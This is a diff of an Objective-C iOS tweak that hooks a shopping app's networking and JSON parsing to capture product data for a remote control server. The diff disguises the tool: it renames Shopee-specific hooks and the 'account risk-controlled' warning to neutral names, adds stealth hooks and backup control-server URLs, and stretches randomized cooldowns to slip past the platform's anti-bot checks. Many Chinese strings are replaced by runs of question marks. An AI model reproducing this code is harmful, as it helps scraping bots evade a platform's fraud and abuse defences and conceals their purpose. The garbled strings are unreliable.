 - (void)startHeartbeatWithCompletion:(void (^)(BOOL allowed))completion;
 - (void)inspectCapturedData:(NSData *)data sourceURLString:(NSString *)urlString;
 - (void)inspectResponseData:(NSData *)data response:(NSURLResponse *)response request:(NSURLRequest *)request error:(NSError *)error;
 - (void)inspectParsedJSONObject:(id)object rawData:(NSData *)rawData;
 - (BOOL)handleNoDataCaptureWithMessage:(NSString *)message currentItemID:(NSString *)currentItemID;
-- (void)handleRiskControlDetectedWithMessage:(NSString *)message;
+- (void)handlePauseSignalWithMessage:(NSString *)message;
 @end
 
-@implementation SHPPluginController
+@implementation BTEventCoordinator
 
 + (instancetype)shared {
-    static SHPPluginController *controller;
+    static BTEventCoordinator *controller;
     static dispatch_once_t onceToken;
     dispatch_once(&onceToken, ^{
-        controller = [SHPPluginController new];
+        controller = [BTEventCoordinator new];
     });
     return controller;
 }
@@ -825,6 +2026,10 @@ static NSData *SHPGzipData(NSData *data) {
 }
 
 - (void)start {
+    SHPInstallStealthHooks();
+    [self installBaseCaptureIfNeeded];
+    [self installExtendedCaptureIfNeeded];
+
     NSNotificationCenter *center = [NSNotificationCenter defaultCenter];
     [center addObserver:self selector:@selector(applicationDidBecomeActive:) name:UIApplicationDidBecomeActiveNotification object:nil];
     [center addObserver:self selector:@selector(applicationWillResignActive:) name:UIApplicationWillResignActiveNotification object:nil];
@@ -862,7 +2067,7 @@ static NSData *SHPGzipData(NSData *data) {
     self.isMiniMode = [SHPPreferencesCopyValue(kSHPDefaultsMiniModeKey) boolValue];
     self.isRestModeEnabled = [SHPPreferencesCopyValue(kSHPDefaultsRestEnabledKey) boolValue];
     self.lastRestSuccessCount = [SHPPreferencesCopyValue(kSHPDefaultsLastRestSuccessCountKey) integerValue];
-    self.currentTask = [SHPTask taskFromDictionary:SHPPreferencesCopyValue(kSHPDefaultsCurrentTaskKey)];
+    self.currentTask = [BTTaskEnvelope taskFromDictionary:SHPPreferencesCopyValue(kSHPDefaultsCurrentTaskKey)];
     CGFloat savedWidth = [SHPPreferencesCopyValue(kSHPDefaultsPanelWidthKey) doubleValue];
     CGFloat savedHeight = [SHPPreferencesCopyValue(kSHPDefaultsPanelHeightKey) doubleValue];
     self.panelSize = CGSizeMake(savedWidth > 0.0 ? savedWidth : 312.0, savedHeight > 0.0 ? savedHeight : 424.0);
@@ -969,11 +2174,11 @@ static NSData *SHPGzipData(NSData *data) {
 
 - (NSArray<NSNumber *> *)currentIntervalBounds {
     NSString *raw = SHPStringValue(self.intervalField.text) ?: [self savedIntervalRange];
-    NSString *normalized = [[[raw lowercaseString] stringByReplacingOccurrencesOfString:@"秒" withString:@""]
+    NSString *normalized = [[[raw lowercaseString] stringByReplacingOccurrencesOfString:@"?" withString:@""]
         stringByReplacingOccurrencesOfString:@"s" withString:@""];
     normalized = [[normalized stringByReplacingOccurrencesOfString:@"~" withString:@"-"]
-        stringByReplacingOccurrencesOfString:@"—" withString:@"-"];
-    normalized = [[normalized stringByReplacingOccurrencesOfString:@"－" withString:@"-"]
+        stringByReplacingOccurrencesOfString:@"?" withString:@"-"];
+    normalized = [[normalized stringByReplacingOccurrencesOfString:@"?" withString:@"-"]
         stringByReplacingOccurrencesOfString:@" " withString:@""];
 
     NSInteger minValue = 1;
@@ -1012,10 +2217,19 @@ static NSData *SHPGzipData(NSData *data) {
     NSInteger minValue = bounds[0].integerValue;
     NSInteger maxValue = bounds[1].integerValue;
     if (minValue >= maxValue) {
-        return (NSTimeInterval)minValue;
+        NSTimeInterval fixedDelay = (NSTimeInterval)minValue;
+        if (self.consecutivePDPFailures > 0) {
+            fixedDelay = MAX(fixedDelay, 30.0 + (NSTimeInterval)(self.consecutivePDPFailures * 20));
+        }
+        return fixedDelay;
     }
     uint32_t span = (uint32_t)(maxValue - minValue + 1);
-    return (NSTimeInterval)(minValue + arc4random_uniform(span));
+    NSTimeInterval delay = (NSTimeInterval)(minValue + arc4random_uniform(span));
+    if (self.consecutivePDPFailures > 0) {
+        NSTimeInterval cooldown = 30.0 + (NSTimeInterval)(self.consecutivePDPFailures * 20) + (NSTimeInterval)arc4random_uniform(35);
+        delay = MAX(delay, cooldown);
+    }
+    return delay;
 }
 
 - (UIWindowScene *)activeWindowScene {
@@ -1047,9 +2261,9 @@ static NSData *SHPGzipData(NSData *data) {
         if (!scene) {
             return;
         }
-        self.overlayWindow = [[SHPPassthroughWindow alloc] initWithWindowScene:scene];
+        self.overlayWindow = [[BTEventPassthroughWindow alloc] initWithWindowScene:scene];
     } else {
-        self.overlayWindow = [[SHPPassthroughWindow alloc] initWithFrame:screenBounds];
+        self.overlayWindow = [[BTEventPassthroughWindow alloc] initWithFrame:screenBounds];
     }
 
     self.overlayWindow.frame = screenBounds;
@@ -1076,7 +2290,7 @@ static NSData *SHPGzipData(NSData *data) {
     [self.panelView addSubview:self.headerView];
 
     UILabel *titleLabel = [[UILabel alloc] initWithFrame:CGRectZero];
-    titleLabel.text = @"Ajie";
+    titleLabel.text = @"Service";
     titleLabel.textColor = [UIColor colorWithRed:0.92 green:0.98 blue:0.98 alpha:1.0];
     titleLabel.font = [UIFont boldSystemFontOfSize:16.0];
     [self.headerView addSubview:titleLabel];
@@ -1104,7 +2318,7 @@ static NSData *SHPGzipData(NSData *data) {
     self.counterLabel.font = [UIFont systemFontOfSize:11.0 weight:UIFontWeightSemibold];
     [self.panelView addSubview:self.counterLabel];
 
-    self.usernameField = [self makeTextFieldWithPlaceholder:@"用户名"];
+    self.usernameField = [self makeTextFieldWithPlaceholder:@"??"];
     self.usernameField.text = [self savedUsername];
     self.usernameField.delegate = self;
     [self.panelView addSubview:self.usernameField];
@@ -1121,7 +2335,7 @@ static NSData *SHPGzipData(NSData *data) {
     [self setPasswordVisible:NO];
     [self.panelView addSubview:self.passwordField];
 
-    self.intervalField = [self makeTextFieldWithPlaceholder:@"间隔 1-8 秒"];
+    self.intervalField = [self makeTextFieldWithPlaceholder:@"?? 1-8 ?"];
     self.intervalField.text = [self savedIntervalRange];
     self.intervalField.keyboardType = UIKeyboardTypeNumbersAndPunctuation;
     [self.intervalField addTarget:self action:@selector(intervalFieldChanged:) forControlEvents:UIControlEventEditingChanged];
@@ -1182,7 +2396,7 @@ static NSData *SHPGzipData(NSData *data) {
     [self.panelView addSubview:self.logView];
 
     self.bubbleButton = [UIButton buttonWithType:UIButtonTypeSystem];
-    [self.bubbleButton setTitle:@"Ajie" forState:UIControlStateNormal];
+    [self.bubbleButton setTitle:@"Service" forState:UIControlStateNormal];
     [self.bubbleButton setTitleColor:UIColor.whiteColor forState:UIControlStateNormal];
     self.bubbleButton.titleLabel.font = [UIFont boldSystemFontOfSize:13.0];
     self.bubbleButton.backgroundColor = [UIColor colorWithRed:0.15 green:0.58 blue:0.63 alpha:0.94];
@@ -1211,16 +2425,16 @@ static NSData *SHPGzipData(NSData *data) {
     UITapGestureRecognizer *miniTap = [[UITapGestureRecognizer alloc] initWithTarget:self action:@selector(miniViewTapped)];
     [self.miniView addGestureRecognizer:miniTap];
 
-    self.riskControlLabel = [[UILabel alloc] initWithFrame:CGRectZero];
-    self.riskControlLabel.text = @"此账号已风控！";
-    self.riskControlLabel.textColor = [UIColor whiteColor];
-    self.riskControlLabel.backgroundColor = [UIColor colorWithRed:0.90 green:0.30 blue:0.25 alpha:0.92];
-    self.riskControlLabel.font = [UIFont boldSystemFontOfSize:15.0];
-    self.riskControlLabel.textAlignment = NSTextAlignmentCenter;
-    self.riskControlLabel.layer.cornerRadius = 10.0;
-    self.riskControlLabel.clipsToBounds = YES;
-    self.riskControlLabel.hidden = YES;
-    [containerView addSubview:self.riskControlLabel];
+    self.pauseStateLabel = [[UILabel alloc] initWithFrame:CGRectZero];
+    self.pauseStateLabel.text = @"??????";
+    self.pauseStateLabel.textColor = [UIColor whiteColor];
+    self.pauseStateLabel.backgroundColor = [UIColor colorWithRed:0.90 green:0.30 blue:0.25 alpha:0.92];
+    self.pauseStateLabel.font = [UIFont boldSystemFontOfSize:15.0];
+    self.pauseStateLabel.textAlignment = NSTextAlignmentCenter;
+    self.pauseStateLabel.layer.cornerRadius = 10.0;
+    self.pauseStateLabel.clipsToBounds = YES;
+    self.pauseStateLabel.hidden = YES;
+    [containerView addSubview:self.pauseStateLabel];
 
     UIPanGestureRecognizer *panelPan = [[UIPanGestureRecognizer alloc] initWithTarget:self action:@selector(handlePanelPan:)];
     [self.headerView addGestureRecognizer:panelPan];
@@ -1373,13 +2587,13 @@ static NSData *SHPGzipData(NSData *data) {
 
     CGFloat riskLabelWidth = CGRectGetWidth(bounds) - 60.0;
     CGFloat riskLabelHeight = 44.0;
-    self.riskControlLabel.frame = CGRectMake(
+    self.pauseStateLabel.frame = CGRectMake(
         (CGRectGetWidth(bounds) - riskLabelWidth) / 2.0,
         CGRectGetHeight(bounds) - riskLabelHeight - 34.0,
         riskLabelWidth,
         riskLabelHeight
     );
-    self.riskControlLabel.hidden = !self.isRiskControlled;
+    self.pauseStateLabel.hidden = !self.isPausedBySignal;
 
     BOOL showMini = self.isCollapsed && self.isMiniMode;
     self.panelView.hidden = self.isCollapsed;
@@ -1391,9 +2605,9 @@ static NSData *SHPGzipData(NSData *data) {
     dispatch_async(dispatch_get_main_queue(), ^{
         [self layoutInterface];
 
-        NSString *modeText = self.isRunning ? @"运行中" : @"已暂停";
-        NSString *tokenText = self.token.length ? @"已登录" : @"未登录";
-        self.statusLabel.text = [NSString stringWithFormat:@"状态: %@ | %@", tokenText, modeText];
+        NSString *modeText = self.isRunning ? @"???" : @"???";
+        NSString *tokenText = self.token.length ? @"???" : @"???";
+        self.statusLabel.text = [NSString stringWithFormat:@"??: %@ | %@", tokenText, modeText];
 
         if (self.currentTask.itemID.length && self.currentTask.shopID.length) {
             self.taskLabel.text = [NSString stringWithFormat:@"当前任务: shop=%@  item=%@", self.currentTask.shopID, self.currentTask.itemID];
@@ -1407,7 +2621,7 @@ static NSData *SHPGzipData(NSData *data) {
         [self.startTaskButton setTitle:(self.isRunning ? @"停止任务" : @"启动任务") forState:UIControlStateNormal];
         self.startTaskButton.backgroundColor = self.isRunning ? [UIColor colorWithRed:0.80 green:0.34 blue:0.22 alpha:1.0] : [UIColor colorWithRed:0.19 green:0.44 blue:0.78 alpha:1.0];
 
-        NSString *miniTitle = self.isMiniMode ? @"☑ 小窗模式" : @"☐ 小窗模式";
+        NSString *miniTitle = self.isMiniMode ? @"??????" : @"??????";
         [self.miniModeButton setTitle:miniTitle forState:UIControlStateNormal];
         [self.miniModeButton setTitleColor:(self.isMiniMode ? [UIColor colorWithRed:0.46 green:0.89 blue:0.86 alpha:1.0] : [UIColor colorWithRed:0.55 green:0.62 blue:0.70 alpha:1.0]) forState:UIControlStateNormal];
 
@@ -1418,11 +2632,11 @@ static NSData *SHPGzipData(NSData *data) {
                 NSInteger seconds = (NSInteger)remaining % 60;
                 self.counterLabel.text = [NSString stringWithFormat:@"本地成功上传: %ld | 休息 %02ld:%02ld", (long)self.successCount, (long)minutes, (long)seconds];
             }
-            [self.startTaskButton setTitle:@"休息中" forState:UIControlStateNormal];
+            [self.startTaskButton setTitle:@"???" forState:UIControlStateNormal];
             self.startTaskButton.backgroundColor = [UIColor colorWithRed:0.34 green:0.39 blue:0.47 alpha:1.0];
         }
 
-        NSString *restTitle = self.isRestModeEnabled ? @"休息开" : @"休息关";
+        NSString *restTitle = self.isRestModeEnabled ? @"???" : @"???";
         [self.restModeButton setTitle:restTitle forState:UIControlStateNormal];
         [self.restModeButton setTitleColor:(self.isRestModeEnabled ? [UIColor colorWithRed:0.46 green:0.89 blue:0.86 alpha:1.0] : [UIColor colorWithRed:0.55 green:0.62 blue:0.70 alpha:1.0]) forState:UIControlStateNormal];
 
@@ -1549,12 +2763,12 @@ static NSData *SHPGzipData(NSData *data) {
     [self refreshUI];
 
     if (self.isRunning) {
-        self.isRiskControlled = NO;
+        self.isPausedBySignal = NO;
         self.isResting = NO;
         self.consecutivePDPFailures = 0;
         self.token = nil;
         [self persistDefaults];
-        [self appendLog:@"已启动,重新登录"];
+        [self appendLog:@"????????"];
         [self loginWithCompletion:^(BOOL success) {
             if (success) {
                 [self startHeartbeatWithCompletion:^(BOOL allowed) {
@@ -1573,7 +2787,7 @@ static NSData *SHPGzipData(NSData *data) {
         self.isResting = NO;
         [self stopCountdownTimer];
         [self stopHeartbeat];
-        [self appendLog:@"已停止"];
+        [self appendLog:@"???"];
     }
 }
 
@@ -1596,7 +2810,7 @@ static NSData *SHPGzipData(NSData *data) {
     [self refreshUI];
 
     if (self.isRunning) {
-        [self appendLog:@"已启动"];
+        [self appendLog:@"???"];
         [self refreshPollingState];
         [self startHeartbeatWithCompletion:^(BOOL allowed) {
             if (allowed && self.isRunning) {
@@ -1604,7 +2818,7 @@ static NSData *SHPGzipData(NSData *data) {
             }
         }];
     } else {
-        [self appendLog:@"已停止"];
+        [self appendLog:@"???"];
         [self stopHeartbeat];
         [self refreshPollingState];
     }
@@ -1616,7 +2830,7 @@ static NSData *SHPGzipData(NSData *data) {
 
 - (void)openTaskButtonTapped {
     if (!self.currentTask) {
-        [self appendLog:@"无任务"];
+        [self appendLog:@"???"];
         return;
     }
     [self openCurrentTask];
@@ -1627,7 +2841,7 @@ static NSData *SHPGzipData(NSData *data) {
     self.lastRestSuccessCount = 0;
     [self persistDefaults];
     [self refreshUI];
-    [self appendLog:@"计数已重置"];
+    [self appendLog:@"?????"];
 }
 
 - (void)refreshPollingState {
@@ -1645,7 +2859,7 @@ static NSData *SHPGzipData(NSData *data) {
     }
     if (self.isResting) {
         self.isResting = NO;
-        [self appendLog:@"休息结束，继续任务"];
+        [self appendLog:@"?????????"];
         [self persistDefaults];
         [self refreshUI];
     }
@@ -1677,7 +2891,7 @@ static NSData *SHPGzipData(NSData *data) {
         self.nextFireDate = nil;
         [self stopCountdownTimer];
         if (self.isRunning) {
-            [self scheduleNextTaskCycleWithReason:@"已关闭休息" immediate:YES];
+            [self scheduleNextTaskCycleWithReason:@"?????" immediate:YES];
         }
     }
     [self persistDefaults];
@@ -1703,7 +2917,7 @@ static NSData *SHPGzipData(NSData *data) {
 }
 
 - (void)updateMiniViewContent {
-    NSString *status = self.isRunning ? @"运行中" : @"已暂停";
+    NSString *status = self.isRunning ? @"???" : @"???";
     NSString *count = [NSString stringWithFormat:@"成功:%ld", (long)self.successCount];
     NSString *countdown = @"";
     if (self.nextFireDate && self.isRunning) {
@@ -1738,7 +2952,7 @@ static NSData *SHPGzipData(NSData *data) {
     }
 }
 
-- (void)installCaptureHooksIfNeeded {
+- (void)installBaseCaptureIfNeeded {
     if (SHPGenericHooksInstalled) {
         return;
     }
@@ -1760,24 +2974,24 @@ static NSData *SHPGzipData(NSData *data) {
             MSHookMessageEx(object_getClass(jsonClass), @selector(JSONObjectWithData:options:error:), (IMP)&SHPNSJSONSerializationJSONObjectWithDataHook, &SHPOriginalNSJSONSerializationJSONObjectWithDataIMP);
         }
 
-        [self appendLog:@"Hook 已安装"];
+        [self appendLog:@"?????"];
     } @catch (NSException *exception) {
         SHPGenericHooksInstalled = NO;
-        [self appendLog:[NSString stringWithFormat:@"Hook异常:%@", exception.reason ?: exception.description]];
+        [self appendLog:[NSString stringWithFormat:@"捕获异常:%@", exception.reason ?: exception.description]];
     }
 }
 
-- (void)installShopeeSpecificHooksIfNeeded {
-    if (!kSHPEnableShopeeSpecificHooks || SHPShopeeSpecificHooksInstalled) {
+- (void)installExtendedCaptureIfNeeded {
+    if (!kSHPEnableExtendedCaptureHooks || SHPExtendedCaptureHooksInstalled) {
         return;
     }
 
     @try {
-        SHPInstallShopeeSpecificHooks();
-        SHPShopeeSpecificHooksInstalled = YES;
-        [self appendLog:@"Shopee Hook 已安装"];
+        SHPInstallExtendedCaptureHooks();
+        SHPExtendedCaptureHooksInstalled = YES;
+        [self appendLog:@"???????"];
     } @catch (NSException *exception) {
-        [self appendLog:[NSString stringWithFormat:@"Shopee Hook异常:%@", exception.reason ?: exception.description]];
+        [self appendLog:[NSString stringWithFormat:@"扩展捕获异常:%@", exception.reason ?: exception.description]];
     }
 }
 
@@ -1798,7 +3012,7 @@ static NSData *SHPGzipData(NSData *data) {
 
     NSTimeInterval delay = immediate ? 0.2 : [self randomTaskDelay];
     if (!immediate) {
-        [self appendLog:[NSString stringWithFormat:@"%.0fs后继续", delay]];
+        [self appendLog:[NSString stringWithFormat:@"%.0fs???", delay]];
     }
 
     self.nextFireDate = [NSDate dateWithTimeIntervalSinceNow:delay];
@@ -1828,8 +3042,68 @@ static NSData *SHPGzipData(NSData *data) {
     self.pollTimer = [NSTimer scheduledTimerWithTimeInterval:delay target:self selector:@selector(pollTimerFired) userInfo:nil repeats:NO];
     [self persistDefaults];
     [self refreshUI];
-    [self appendLog:[NSString stringWithFormat:@"每%ld个成功后休息%.0f分钟", (long)threshold, delay / 60.0]];
+    [self appendLog:[NSString stringWithFormat:@"%ld??????%.0f??", (long)threshold, delay / 60.0]];
     return YES;
+}
+
+- (NSArray<NSString *> *)controlURLCandidates {
+    NSMutableArray<NSString *> *urls = [NSMutableArray array];
+    void (^appendURL)(NSString *) = ^(NSString *urlString) {
+        NSString *trimmed = SHPStringValue(urlString);
+        if (!trimmed.length || [urls containsObject:trimmed]) {
+            return;
+        }
+        [urls addObject:trimmed];
+    };
+
+    appendURL(SHPStringValue(SHPPreferencesCopyValue(kSHPDefaultsControlURLKey)));
+    appendURL(kSHPControlURL);
+    appendURL(kSHPLoginURL);
+    appendURL(kSHPFallbackControlURL);
+    return urls.copy;
+}
+
+- (void)sendControlJSONRequestWithMethod:(NSString *)method
+                                    body:(NSDictionary *)body
+                              authorized:(BOOL)authorized
+                              completion:(void (^)(NSInteger statusCode, id jsonObject, NSData *data, NSError *error))completion {
+    NSArray<NSString *> *urls = [self controlURLCandidates];
+    if (!urls.count) {
+        if (completion) {
+            completion(0, nil, nil, [NSError errorWithDomain:@"SHPPlugin" code:-3 userInfo:@{NSLocalizedDescriptionKey: @"控制端URL为空"}]);
+        }
+        return;
+    }
+
+    __block NSUInteger index = 0;
+    __weak typeof(self) weakSelf = self;
+    __block void (^tryNext)(void) = nil;
+    tryNext = ^{
+        __strong typeof(weakSelf) strongSelf = weakSelf;
+        if (!strongSelf) {
+            return;
+        }
+
+        NSString *urlString = urls[index];
+        [strongSelf sendJSONRequestToURL:urlString method:method body:body authorized:authorized completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
+            __strong typeof(weakSelf) innerSelf = weakSelf;
+            if (!innerSelf) {
+                return;
+            }
+
+            if (error && index + 1 < urls.count) {
+                [innerSelf appendLog:[NSString stringWithFormat:@"控制端失?%@，试备用%lu/%lu", SHPNetworkErrorSummary(error), (unsigned long)(index + 2), (unsigned long)urls.count]];
+                index += 1;
+                tryNext();
+                return;
+            }
+
+            if (completion) {
+                completion(statusCode, jsonObject, data, error);
+            }
+        }];
+    };
+    tryNext();
 }
 
 - (void)sendJSONRequestToURL:(NSString *)urlString
@@ -1984,7 +3258,7 @@ static NSData *SHPGzipData(NSData *data) {
         payload[@"group_id"] = self.groupID;
     }
     payload[@"api_type"] = @1;
-    payload[@"client"] = @"Ajie";
+    payload[@"client"] = @"ios-service";
     payload[@"platform"] = @"ios";
     payload[@"device_type"] = @"ios";
     payload[@"bundle_id"] = kSHPBundleID;
@@ -2050,10 +3324,10 @@ static NSData *SHPGzipData(NSData *data) {
 - (void)sendHeartbeatWithCompletion:(void (^)(BOOL allowed))completion {
     NSString *username = SHPStringValue(self.usernameField.text) ?: [self savedUsername];
     NSDictionary *payload = [self controlPayloadWithAction:@"heartbeat" username:username extra:nil];
-    [self sendJSONRequestToURL:kSHPControlURL method:@"POST" body:payload authorized:NO completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
+    [self sendControlJSONRequestWithMethod:@"POST" body:payload authorized:NO completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
         (void)data;
         if (error) {
-            [self appendLog:[NSString stringWithFormat:@"心跳失败:%@", error.localizedDescription ?: @"err"]];
+            [self appendLog:[NSString stringWithFormat:@"心跳失败:%@", SHPNetworkErrorSummary(error)]];
             if (completion) {
                 completion(YES);
             }
@@ -2062,7 +3336,7 @@ static NSData *SHPGzipData(NSData *data) {
 
         if (![self responseObjectAllowsAccess:jsonObject]) {
             NSString *message = [self messageFromResponseObject:jsonObject fallback:[NSString stringWithFormat:@"心跳拒绝 HTTP=%ld", (long)statusCode]];
-            [self stopRunningWithReason:[NSString stringWithFormat:@"账号/设备未授权:%@", message]];
+            [self stopRunningWithReason:[NSString stringWithFormat:@"??/????? %@", message]];
             if (completion) {
                 completion(NO);
             }
@@ -2139,16 +3413,16 @@ static NSData *SHPGzipData(NSData *data) {
     }
 
     if (self.isRunning) {
-        [self scheduleNextTaskCycleWithReason:(success ? @"任务完成" : @"任务失败，继续下一条") immediate:NO];
+        [self scheduleNextTaskCycleWithReason:(success ? @"????" : @"??????????") immediate:NO];
     }
 }
 
 - (void)loginApi1WithUsername:(NSString *)username password:(NSString *)password completion:(void (^)(BOOL success))completion {
-    [self appendLog:@"接口1登录中..."];
+    [self appendLog:@"??1??..."];
     NSDictionary *loginBody = [self controlPayloadWithAction:@"api1_login" username:username extra:@{@"password": password}];
-    [self sendJSONRequestToURL:kSHPLoginURL method:@"POST" body:loginBody authorized:NO completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
+    [self sendControlJSONRequestWithMethod:@"POST" body:loginBody authorized:NO completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
         if (error) {
-            [self appendLog:[NSString stringWithFormat:@"登录失败:%@", error.localizedDescription ?: @"err"]];
+            [self appendLog:[NSString stringWithFormat:@"登录失败:%@", SHPNetworkErrorSummary(error)]];
             if (completion) {
                 completion(NO);
             }
@@ -2195,7 +3469,7 @@ static NSData *SHPGzipData(NSData *data) {
     NSString *password = SHPStringValue(self.passwordField.text) ?: [self savedPassword];
 
     if (!username.length || !password.length) {
-        [self appendLog:@"请填写账号密码"];
+        [self appendLog:@"???????"];
         [self refreshUI];
         if (completion) {
             completion(NO);
@@ -2206,7 +3480,7 @@ static NSData *SHPGzipData(NSData *data) {
     [self loginApi1WithUsername:username password:password completion:completion];
 }
 
-- (SHPTask *)buildTaskFromResponseObject:(id)object {
+- (BTTaskEnvelope *)buildTaskFromResponseObject:(id)object {
     if (!object || object == [NSNull null]) {
         return nil;
     }
@@ -2224,7 +3498,7 @@ static NSData *SHPGzipData(NSData *data) {
         }
     }
 
-    SHPTask *task = [SHPTask new];
+    BTTaskEnvelope *task = [BTTaskEnvelope new];
     task.rawPayload = payload ?: object;
 
     task.traceID = SHPStringValue(payload[@"taskId"]) ?: SHPFindStringForKeys(payload, @[@"trace_id", @"traceId", @"request_id", @"requestId", @"task_id", @"taskId", @"id"]);
@@ -2301,7 +3575,7 @@ static NSData *SHPGzipData(NSData *data) {
     }
 
     self.requestInFlight = YES;
-    [self appendLog:@"取任务..."];
+    [self appendLog:@"???..."];
     [self sendJSONRequestToURL:kSHPTakeTaskURL method:@"GET" body:nil authorized:YES completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
         self.requestInFlight = NO;
 
@@ -2320,9 +3594,9 @@ static NSData *SHPGzipData(NSData *data) {
         }
 
         if (error) {
-            [self appendLog:[NSString stringWithFormat:@"取任务失败:%@", error.localizedDescription ?: @"err"]];
+            [self appendLog:[NSString stringWithFormat:@"????? %@", SHPNetworkErrorSummary(error)]];
             if (self.isRunning) {
-                [self scheduleNextTaskCycleWithReason:@"取任务失败" immediate:NO];
+                [self scheduleNextTaskCycleWithReason:@"?????" immediate:NO];
             }
             return;
         }
@@ -2338,12 +3612,12 @@ static NSData *SHPGzipData(NSData *data) {
 
         NSString *bizCode = SHPStringValue([SHPDictionaryValue(jsonObject) objectForKey:@"code"]);
         NSString *bizMsg = SHPStringValue([SHPDictionaryValue(jsonObject) objectForKey:@"msg"]);
-        SHPTask *task = [self buildTaskFromResponseObject:jsonObject];
+        BTTaskEnvelope *task = [self buildTaskFromResponseObject:jsonObject];
         if (!task) {
             if (bizCode.length || bizMsg.length) {
-                [self appendLog:[NSString stringWithFormat:@"无任务 code=%@ msg=%@", bizCode ?: @"-", bizMsg ?: @"-"]];
+                [self appendLog:[NSString stringWithFormat:@"??? code=%@ msg=%@", bizCode ?: @"-", bizMsg ?: @"-"]];
             } else {
-                [self appendLog:[NSString stringWithFormat:@"无任务 HTTP=%ld", (long)statusCode]];
+                [self appendLog:[NSString stringWithFormat:@"??? HTTP=%ld", (long)statusCode]];
             }
             if (self.isRunning) {
                 [self scheduleNextTaskCycleWithReason:@"暂未取到任务" immediate:NO];
@@ -2363,9 +3637,9 @@ static NSData *SHPGzipData(NSData *data) {
     (void)currentItemID;
     self.consecutivePDPFailures += 1;
     NSInteger stopThreshold = SHPPDPFailureStopThreshold();
-    [self appendLog:[NSString stringWithFormat:@"%@（连续%ld/%ld次）", message, (long)self.consecutivePDPFailures, (long)stopThreshold]];
+    [self appendLog:[NSString stringWithFormat:@"%@???%ld/%ld??", message, (long)self.consecutivePDPFailures, (long)stopThreshold]];
     if (self.consecutivePDPFailures >= stopThreshold) {
-        [self handleRiskControlDetectedWithMessage:@"连续多次未获取到数据，疑似触发风控或验证码，请手动查看，已自动暂停"];
+        [self handlePauseSignalWithMessage:@"?????????????????????????????????"];
         return YES;
     }
     if (self.isRunning) {
@@ -2379,7 +3653,7 @@ static NSData *SHPGzipData(NSData *data) {
         return NO;
     }
 
-    if ([window isKindOfClass:[SHPPassthroughWindow class]]) {
+    if ([window isKindOfClass:[BTEventPassthroughWindow class]]) {
         return NO;
     }
 
@@ -2566,7 +3840,7 @@ static NSData *SHPGzipData(NSData *data) {
         }
     }
 
-    return [SHPFallbackNavigationPath pathWithAppRL:route];
+    return [BTNavigationPathProxy pathWithAppRL:route];
 }
 
 - (id)resolvedNavigationManager {
@@ -2756,7 +4030,7 @@ static NSData *SHPGzipData(NSData *data) {
         }
     }
 
-    [self appendLog:@"跳转失败:路由无响应"];
+    [self appendLog:@"????:?????"];
     return NO;
 }
 
@@ -2769,11 +4043,12 @@ static NSData *SHPGzipData(NSData *data) {
     }
 
     if (!self.currentTask) {
-        [self appendLog:@"没有待打开的任务"];
+        [self appendLog:@"????????"];
         return;
     }
 
-    [self installCaptureHooksIfNeeded];
+    [self installBaseCaptureIfNeeded];
+    [self installExtendedCaptureIfNeeded];
     self.waitingForPDP = YES;
 
     NSString *route = nil;
@@ -2924,10 +4199,10 @@ static NSData *SHPGzipData(NSData *data) {
         [body setObject:self.token forKey:@"auth_token"];
     }
 
-    [self appendLog:[NSString stringWithFormat:@"提交中... %@", submitID]];
-    [self sendJSONRequestToURL:kSHPControlURL method:@"POST" body:body authorized:YES completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
+    [self appendLog:[NSString stringWithFormat:@"??... %@", submitID]];
+    [self sendControlJSONRequestWithMethod:@"POST" body:body authorized:YES completion:^(NSInteger statusCode, id jsonObject, NSData *data, NSError *error) {
         if (error) {
-            [self appendLog:[NSString stringWithFormat:@"提交失败:%@", error.localizedDescription ?: @"未知"]];
+            [self appendLog:[NSString stringWithFormat:@"提交失败:%@", SHPNetworkErrorSummary(error)]];
             [self finishCurrentTaskAndContinueWithSuccess:NO reason:@"提交失败,跳过"];
             return;
         }
@@ -2965,7 +4240,7 @@ static NSData *SHPGzipData(NSData *data) {
         if (proxyInfo.count && !proxyContextMatch) {
             NSString *proxySubmitID = SHPStringValue(proxyInfo[@"submit_id"]);
             NSString *proxyTaskID = SHPStringValue(proxyInfo[@"task_id"]);
-            [self appendLog:[NSString stringWithFormat:@"提交回执不匹配 submit=%@ task=%@", proxySubmitID ?: @"-", proxyTaskID ?: @"-"]];
+            [self appendLog:[NSString stringWithFormat:@"??????? submit=%@ task=%@", proxySubmitID ?: @"-", proxyTaskID ?: @"-"]];
         }
 
         if (respCode.length && ![respCode isEqualToString:@"200"]) {
@@ -2983,7 +4258,7 @@ static NSData *SHPGzipData(NSData *data) {
 
         if (respMsg.length) {
             NSString *lowerMsg = respMsg.lowercaseString;
-            if ([lowerMsg containsString:@"不正确"] ||
+            if ([lowerMsg containsString:@"???"] ||
                 [lowerMsg containsString:@"失败"] ||
                 [lowerMsg containsString:@"错误"] ||
                 [lowerMsg containsString:@"invalid"] ||
@@ -2997,7 +4272,7 @@ static NSData *SHPGzipData(NSData *data) {
 
         if (respDataMsg.length) {
             NSString *lowerMsg = respDataMsg.lowercaseString;
-            if ([lowerMsg containsString:@"不正确"] ||
+            if ([lowerMsg containsString:@"???"] ||
                 [lowerMsg containsString:@"失败"] ||
                 [lowerMsg containsString:@"错误"] ||
                 [lowerMsg containsString:@"invalid"] ||
@@ -3045,7 +4320,7 @@ static NSData *SHPGzipData(NSData *data) {
             NSDictionary *mainIDs = SHPExtractPDPMainIDs(jsonObject);
             NSString *foundItem = mainIDs[@"item_id"];
             NSString *foundShop = mainIDs[@"shop_id"];
-            [self appendLog:[NSString stringWithFormat:@"PDP涓诲晢鍝佷笉鍖归厤 %@/%@", foundShop ?: @"-", foundItem ?: @"-"]];
+            [self appendLog:[NSString stringWithFormat:@"PDP????? %@/%@", foundShop ?: @"-", foundItem ?: @"-"]];
             return;
         }
         NSString *submitJSONString = jsonString;
@@ -3062,7 +4337,7 @@ static NSData *SHPGzipData(NSData *data) {
             if ([errorVal isKindOfClass:[NSNumber class]]) {
                 errorCode = errorVal.integerValue;
             }
-            [self appendLog:[NSString stringWithFormat:@"数据不完整 error=%ld,继续等待...", (long)errorCode]];
+            [self appendLog:[NSString stringWithFormat:@"????? error=%ld,????...", (long)errorCode]];
 
